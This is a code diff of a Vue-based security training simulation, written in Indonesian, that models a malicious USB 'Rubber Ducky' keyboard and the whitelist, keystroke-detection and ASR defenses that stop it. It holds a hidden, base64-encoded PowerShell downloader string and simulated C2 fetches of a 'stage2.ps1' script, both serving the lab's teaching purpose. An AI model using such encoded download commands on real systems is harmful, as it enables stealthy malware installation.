@@ -4,25 +4,27 @@ import { reactive } from "vue";
 import { lab, machine, toast } from "./labStore.js";
 import { VID, DOM, IP, labNow } from "./labData.js";
 import { wazuhPush } from "./wazuhData.js";
-import { sbProc, sbDns, sbConn, sbHttp, sbThreat, sbEvent, sbDuck } from "./sandbox.js";
+import { sb, sbProc, sbDns, sbConn, sbHttp, sbThreat, sbEvent, sbDuck } from "./sandbox.js";
 import { markTask } from "./tasks.js";
+import { MALWARE } from "./malware.js";
+import { tensiDetect } from "./tensi.js";
 
 export const DEVS = [
-  { id: "duck", name: "Flashdisk \"DATA GAJI 2026\"", sub: "Ditemukan di lobi kantor. Tidak ada yang tahu pemiliknya.", label: "DATA GAJI 2026", body: "#22252c", tag: "#f2c94c",
+  { id: "duck", name: "Flashdisk merah \"DATA GAJI 2026\"", sub: "Ditemukan di lobi kantor. Tidak ada yang tahu pemiliknya. Berisi malware.", label: "DATA GAJI 2026", body: "#c8102e", tag: "#ffe08a",
     vid: VID, hw: "HID Keyboard Device (Arduino LLC)", cls: "Keyboard", kind: "hid" },
-  { id: "office", name: "Flashdisk kantor (SanDisk)", sub: "Inventaris TI, aset SLN-USB-0117. Terdaftar di daftar perangkat.", label: "SLN-USB-0117", body: "#b4202e", tag: "#e9eef8",
+  { id: "office", name: "Flashdisk kantor abu-abu (SanDisk)", sub: "Inventaris TI, aset SLN-USB-0117. Terdaftar di daftar perangkat. Aman.", label: "SLN-USB-0117", body: "#4a5568", tag: "#e9eef8",
     vid: "VID_0781&PID_5583", hw: "SanDisk Ultra Fit USB Device", cls: "DiskDrive", kind: "storage" }
 ];
 const PAYLOAD = "powershell -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAGMALgBEAG8AdwBuAGwAbwBhAGQA";
 
 export const usb = reactive({
   plugged: null,            // { dev, state: enum|ok|blocked, typing }
-  log: [],                  // log kejadian USB Guard
+  log: [],                  // log perangkat (tab Kontrol USB di Tensi)
   tl: [],                   // timeline monitor serangan
   result: null,             // { kind, title, text }
   ghost: null,              // flashdisk yang sedang diseret { dev, x, y }
   near: false,              // kursor dekat port USB
-  // Kebijakan yang sedang diterapkan (draf ada di aplikasi USB Guard)
+  // Kebijakan yang sedang diterapkan (draf ada di Tensi, tab Kontrol USB)
   pol: { wl: false, list: ["VID_046D&PID_C52B  # Logitech Unifying Receiver"], ksi: false, asr: false, applied: false }
 });
 
@@ -43,7 +45,10 @@ function ev(id, src, msg, lvl) {
 function tl(msg, cls) { usb.tl.push({ s: ((Date.now() - t0) / 1000).toFixed(2), msg, cls: cls || "" }); }
 function result(kind, title, text) {
   usb.result = { kind, title, text };
-  if (usb.pol.applied && (title === "Serangan dicegah" || title === "Tertahan di lapis terakhir")) markTask("blocked");
+  if (usb.pol.applied && (title === "Serangan dicegah" || title === "Tertahan di lapis terakhir")) {
+    markTask("blocked");
+    lab.safe = { full: title === "Serangan dicegah", by: sb.duck.by, text };
+  }
 }
 
 /** Get-PnpDevice lokal (SOC-WS01) ikut melihat perangkat yang sedang dicolok. */
@@ -94,12 +99,13 @@ export async function plug(dev) {
     notify("Instalasi perangkat diblokir", "Perangkat ini diblokir oleh kebijakan sistem. Hubungi admin TI.", "warn");
     if (dev.kind === "hid") {
       avAlert("block", "Perangkat berbahaya diblokir", "Flashdisk ini menyamar sebagai keyboard dan tidak ada di whitelist. Perangkat tidak dipasang.",
-        [["Perangkat", dev.hw], ["VID/PID", dev.vid], ["Ancaman", "HackTool:HID/RubberDucky"], ["Tindakan", "Diblokir oleh kebijakan"]]);
+        [["Perangkat", dev.hw], ["VID/PID", dev.vid], ["Ancaman", MALWARE.device], ["Tindakan", "Diblokir oleh kebijakan"]]);
       sbDuck(2, "Whitelist perangkat (Device Installation Restrictions)");
-      sbThreat("sus", "HackTool:HID/RubberDucky diblokir", dev.hw + " [" + dev.vid + "] tidak ada di whitelist, driver tidak dipasang", "T1200");
+      sbThreat("sus", MALWARE.device + " diblokir", dev.hw + " [" + dev.vid + "] tidak ada di whitelist, driver tidak dipasang", "T1200");
+      tensiDetect("blocked", dev.vid);
       result("good", "Serangan dicegah", "Rubber Ducky diblokir saat instalasi driver, sebelum sempat mengetik satu karakter pun.");
     } else { sbThreat("info", "Perangkat penyimpanan diblokir kebijakan", dev.hw + " [" + dev.vid + "]", ""); }
-    if (dev.kind !== "hid") result("warn", "Flashdisk sah ikut terblokir", "Perangkat kantor ini belum ada di whitelist. Tambahkan " + dev.vid + " di USB Guard lalu terapkan ulang.");
+    if (dev.kind !== "hid") result("warn", "Flashdisk sah ikut terblokir", "Perangkat kantor ini belum ada di whitelist. Tambahkan " + dev.vid + " di Tensi (tab Kontrol USB) lalu terapkan ulang.");
     return;
   }
   usb.plugged.state = "ok";
@@ -110,9 +116,11 @@ export async function plug(dev) {
     return;
   }
   if (usb.pol.wl) tl("Peringatan: " + dev.vid + " ADA di whitelist, jadi diizinkan.", "bad");
-  avAlert("bad", "Peringatan: virus terdeteksi!", "Flashdisk yang baru dicolok terdaftar sebagai KEYBOARD dan mulai mengetik perintah sendiri. Segera cabut perangkat ini!",
-    [["Perangkat", dev.hw], ["VID/PID", dev.vid], ["Ancaman", "HackTool:HID/RubberDucky"], ["Tingkat", "Berbahaya"]]);
-  sbThreat("mal", "HackTool:HID/RubberDucky", "Perangkat berlabel flashdisk mendaftar sebagai KEYBOARD (" + dev.vid + ") dan mengetik perintah otomatis", "T1200");
+  notify("Tensi menemukan ancaman", MALWARE.device + " pada " + dev.vid, "bad");
+  avAlert("bad", "Tensi menemukan ancaman!", "Flashdisk merah yang baru dicolok terdaftar sebagai KEYBOARD dan mulai mengetik perintah sendiri untuk memasang malware " + MALWARE.family + ". Segera cabut perangkat ini!",
+    [["Perangkat", dev.hw], ["VID/PID", dev.vid], ["Ancaman", MALWARE.device], ["Tingkat", "Berbahaya"]]);
+  sbThreat("mal", MALWARE.device, "Perangkat berlabel flashdisk mendaftar sebagai KEYBOARD (" + dev.vid + ") dan mengetik perintah otomatis", "T1200");
+  tensiDetect("device", dev.vid);
   return loggedIn() ? attack(id, dev) : lockedAttack(id);
 }
 
@@ -129,11 +137,11 @@ async function attack(id, dev) {
   if (!live(id)) return closeRun();
   if (!done && usb.pol.ksi) {
     setTyping(false); usb.plugged.state = "blocked";
-    tl("USB Guard: 12 karakter dalam 11 ms (~1090 cps) > ambang 30 cps -> keyboard baru dinonaktifkan", "good");
-    ev(4101, "USB Guard", "Keystroke injection terdeteksi dari " + dev.vid + " (1090 cps). Perangkat dinonaktifkan.", "warn");
-    sbDuck(3, "Deteksi keystroke injection (USB Guard)");
-    sbThreat("sus", "Keystroke injection dihentikan USB Guard", "~1090 karakter/detik dari " + dev.vid + ", keyboard dinonaktifkan sebelum ENTER", "T1200 · T1059.001");
-    notify("USB Guard", "Keyboard baru mengetik terlalu cepat dan telah dinonaktifkan.", "warn");
+    tl("Tensi: 12 karakter dalam 11 ms (~1090 cps) > ambang 30 cps -> keyboard baru dinonaktifkan", "good");
+    ev(4101, "Tensi", "Keystroke injection terdeteksi dari " + dev.vid + " (1090 cps). Perangkat dinonaktifkan.", "warn");
+    sbDuck(3, "Deteksi keystroke injection (Tensi)");
+    sbThreat("sus", "Keystroke injection dihentikan Tensi", "~1090 karakter/detik dari " + dev.vid + ", keyboard dinonaktifkan sebelum ENTER", "T1200 · T1059.001");
+    notify("Tensi", "Keyboard baru mengetik terlalu cepat dan telah dinonaktifkan.", "warn");
     await wait(900); closeRun();
     avAlert("block", "Ancaman dihentikan", "Keyboard palsu mengetik ~1090 karakter/detik dan telah dinonaktifkan sebelum perintah dijalankan.",
       [["Perangkat", dev.hw], ["VID/PID", dev.vid], ["Tindakan", "Perangkat dinonaktifkan"]]);
@@ -145,10 +153,11 @@ async function attack(id, dev) {
     ev(1121, "Defender", "Attack Surface Reduction memblokir: powershell.exe -nop -w hidden -enc ...", "warn");
     sbProc("powershell.exe", "powershell -nop -w hidden -enc " + PAYLOAD, "sus", "Diblokir ASR sebelum berjalan").state = "exit";
     sbDuck(4, "Microsoft Defender ASR");
-    sbThreat("sus", "Trojan:PowerShell/Downloader diblokir ASR", "powershell.exe -EncodedCommand dengan jendela tersembunyi dari keyboard palsu", "T1059.001 · T1027");
-    notify("Keamanan Windows", "Tindakan ini diblokir oleh kebijakan organisasi Anda (ASR).", "warn");
+    sbThreat("sus", MALWARE.payload + " diblokir ASR", "powershell.exe -EncodedCommand dengan jendela tersembunyi dari keyboard palsu", "T1059.001 · T1027");
+    tensiDetect("asr");
+    notify("Tensi", "Tindakan ini diblokir oleh kebijakan organisasi Anda (ASR).", "warn");
     avAlert("block", "Skrip berbahaya diblokir (ASR)", "PowerShell tersembunyi dari keyboard palsu diblokir. Perangkat masih tercolok: cabut sekarang.",
-      [["Proses", "powershell.exe -nop -w hidden -enc ..."], ["Ancaman", "Trojan:PowerShell/Downloader"], ["Tindakan", "Diblokir"]]);
+      [["Proses", "powershell.exe -nop -w hidden -enc ..."], ["Ancaman", MALWARE.payload], ["Tindakan", "Diblokir"]]);
     result("warn", "Tertahan di lapis terakhir", "Ducky berhasil mengetik, tetapi payload dihentikan ASR. Keyboard palsu masih aktif dan bisa mencoba payload lain. Aktifkan whitelist atau deteksi keystroke untuk menghentikannya lebih awal.");
     return;
   }
@@ -164,10 +173,11 @@ async function attack(id, dev) {
   sbConn(ps, IP, 443, DOM, "mal"); sbHttp(ps, "GET", "https://" + DOM + "/stage2.ps1", 200, "4.1 Kb", "script", "mal");
   sbDuck(5);
   sbThreat("mal", "Koneksi ke server C2", "powershell.exe -> " + DOM + " (" + IP + ":443), mengunduh stage2.ps1", "T1071.001 · T1105", ps.pid, ps.name);
+  tensiDetect("payload");
   const secs = ((Date.now() - t0) / 1000).toFixed(1);
-  avAlert("bad", "Komputer Anda terinfeksi!", "Malware dari flashdisk berhasil berjalan dan terhubung ke server penyerang. Putuskan jaringan dan laporkan ke tim TI.",
-    [["Ancaman", "Trojan:PowerShell/Downloader"], ["Proses", "powershell.exe (tersembunyi)"], ["Koneksi", IP + ":443 (" + DOM + ")"], ["Status", "Aktif - tidak dibersihkan"]]);
-  result("bad", "Laptop terkompromi dalam " + secs + " detik", "Tanpa proteksi, flashdisk asing = keyboard yang mengetik perintah jahat lebih cepat dari manusia. Buka USB Guard di desktop, terapkan whitelist, lalu colokkan ulang.");
+  avAlert("bad", "Tensi: komputer terinfeksi " + MALWARE.family + "!", "Malware " + MALWARE.family + " dari flashdisk berhasil berjalan dan terhubung ke server penyerang. Buka Tensi untuk langkah deteksi dan solusinya.",
+    [["Ancaman", MALWARE.payload], ["Proses", "powershell.exe (tersembunyi)"], ["Koneksi", IP + ":443 (" + DOM + ")"], ["Status", "Aktif - tidak dibersihkan"]]);
+  result("bad", "Laptop terkompromi dalam " + secs + " detik", "Tanpa proteksi, flashdisk asing = keyboard yang mengetik perintah jahat lebih cepat dari manusia. Buka Tensi, tab Kontrol USB, terapkan pelindung, lalu colokkan ulang.");
 }
 
 async function lockedAttack(id) {
@@ -192,12 +202,12 @@ export function unplug() {
 
 export function resetMonitor() { unplug(); avClear(); usb.tl = []; t0 = 0; usb.result = null; }
 
-/** Terapkan kebijakan dari aplikasi USB Guard (gpupdate /force). */
+/** Terapkan kebijakan dari Tensi, tab Kontrol USB (gpupdate /force). */
 export function applyPolicy(draft) {
   markTask("policy");
   Object.assign(usb.pol, { wl: draft.wl, ksi: draft.ksi, asr: draft.asr, applied: true, list: draft.list.split("\n").map(s => s.trim()).filter(Boolean) });
   const ids = idsOf(usb.pol.list), duckOk = ids.includes(VID.toUpperCase());
-  ev(4100, "USB Guard", "Kebijakan diterapkan: whitelist=" + (usb.pol.wl ? "ON (" + ids.length + " ID)" : "OFF") + ", keystroke=" + (usb.pol.ksi ? "ON" : "OFF") + ", ASR=" + (usb.pol.asr ? "ON" : "OFF"));
+  ev(4100, "Tensi", "Kebijakan diterapkan: whitelist=" + (usb.pol.wl ? "ON (" + ids.length + " ID)" : "OFF") + ", keystroke=" + (usb.pol.ksi ? "ON" : "OFF") + ", ASR=" + (usb.pol.asr ? "ON" : "OFF"));
   if (usb.pol.wl && duckOk) toast("Peringatan: " + VID + " (Arduino) ada di whitelist!");
   else toast("Kebijakan diterapkan. Colokkan ulang perangkat untuk menguji.");
 }
